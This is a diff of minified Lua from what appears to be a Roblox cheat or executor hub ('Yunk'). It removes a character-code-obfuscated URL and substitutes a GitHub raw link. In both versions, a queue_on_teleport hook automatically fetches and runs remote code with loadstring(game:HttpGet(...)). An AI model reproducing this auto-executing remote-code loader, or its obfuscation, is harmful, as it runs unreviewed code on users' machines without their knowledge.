@@ -38223,8 +38223,7 @@ end)pcall(function()local hs=game:GetService('HttpService')if isfile and isfile(
 'Yunk/autoexecute.json')then local ok,data=pcall(hs.JSONDecode,hs,readfile(
 'Yunk/autoexecute.json'))if ok and type(data)=='table'then _nvL._nv_autoexec=
 data end end end)do local qot=queue_on_teleport or queueonteleport if type(qot)
-=='function'then local _s={104,116,116,112,115,58,47,47,110,111,118,111,108,105,
-110,101,46,112,114,111}local _u=''for _,v in _s do _u=_u..string.char(v)end qot(
+=='function'then qot(
 [[            do
                 local LOCK = "Yunk/.exec_lock"
                 local now = os.time()
@@ -38241,27 +38240,27 @@ data end end end)do local qot=queue_on_teleport or queueonteleport if type(qot)
             end)
             if ok and type(data) == "table" and data.autoExecEnabled == false then return end
             if not game:IsLoaded() then game.Loaded:Wait() end
-            loadstring(game:HttpGet("]]
-.._u..'"))()\n        ')end end _G._nv_propertyTweens=setmetatable({},{__mode=
-'k'})local _nvTextLock=setmetatable({},{__mode='k'})function _nvL.
-_nvTextLockState(uiScale)local state=_nvTextLock[uiScale]if state~=nil then
-return state or nil end local host=uiScale.Parent if not(host and host:IsA(
-'GuiObject'))then _nvTextLock[uiScale]=false return nil end local function
-nested(d)local p=d.Parent while p and p~=host do if p:IsA('GuiObject')then local
-u=p:FindFirstChildOfClass('UIScale')if u and u.Name~='TextLock'then return true
-end end p=p.Parent end return false end local texts={}for _,d in host:
-GetDescendants()do if(d:IsA('TextLabel')or d:IsA('TextBox')or(d:IsA('TextButton'
-)and d.Text~=''))and not d.TextScaled and not nested(d)then if#texts>=8 then
-_nvTextLock[uiScale]=false return nil end texts[#texts+1]=d end end if#texts==0
-then _nvTextLock[uiScale]=false return nil end state={on=false,list={}}for i=1,#
-texts do local lock=createInstance('UIScale',{Name='TextLock',Parent=texts[i]})
-state.list[i]=lock end _nvTextLock[uiScale]=state uiScale:
-GetPropertyChangedSignal('Scale'):Connect(function()local current=_nvTextLock[
-uiScale]if not current then return end local inv=1 if current.on then local s=
-uiScale.Scale if s>0.05 and math.abs(s-1)>=0.004 then inv=1/s end end for i=1,#
-current.list do local lock=current.list[i]if lock.Parent and math.abs(lock.Scale
--inv)>0.0008 then lock.Scale=inv end end end)return state end local
-_nvTextService=game:GetService('TextService')function _G._nvFitText(label,
+            loadstring(game:HttpGet("https://raw.githubusercontent.com/r10sports2024-cmd/yunk/main/public/yunk.lua"))()
+        ]]
+)end end _G._nv_propertyTweens=setmetatable({},{__mode='k'})local _nvTextLock=
+setmetatable({},{__mode='k'})function _nvL._nvTextLockState(uiScale)local state=
+_nvTextLock[uiScale]if state~=nil then return state or nil end local host=
+uiScale.Parent if not(host and host:IsA('GuiObject'))then _nvTextLock[uiScale]=
+false return nil end local function nested(d)local p=d.Parent while p and p~=
+host do if p:IsA('GuiObject')then local u=p:FindFirstChildOfClass('UIScale')if u
+and u.Name~='TextLock'then return true end end p=p.Parent end return false end
+local texts={}for _,d in host:GetDescendants()do if(d:IsA('TextLabel')or d:IsA(
+'TextBox')or(d:IsA('TextButton')and d.Text~=''))and not d.TextScaled and not
+nested(d)then if#texts>=8 then _nvTextLock[uiScale]=false return nil end texts[#
+texts+1]=d end end if#texts==0 then _nvTextLock[uiScale]=false return nil end
+state={on=false,list={}}for i=1,#texts do local lock=createInstance('UIScale',{
+Name='TextLock',Parent=texts[i]})state.list[i]=lock end _nvTextLock[uiScale]=
+state uiScale:GetPropertyChangedSignal('Scale'):Connect(function()local current=
+_nvTextLock[uiScale]if not current then return end local inv=1 if current.on
+then local s=uiScale.Scale if s>0.05 and math.abs(s-1)>=0.004 then inv=1/s end
+end for i=1,#current.list do local lock=current.list[i]if lock.Parent and math.
+abs(lock.Scale-inv)>0.0008 then lock.Scale=inv end end end)return state end
+local _nvTextService=game:GetService('TextService')function _G._nvFitText(label,
 maxSize,minSize)if not(label and label.Parent)or label:GetAttribute('_nvFit')
 then return end label:SetAttribute('_nvFit',true)label.TextScaled=false maxSize,
 minSize=maxSize or label.TextSize,minSize or 8 local pending=false
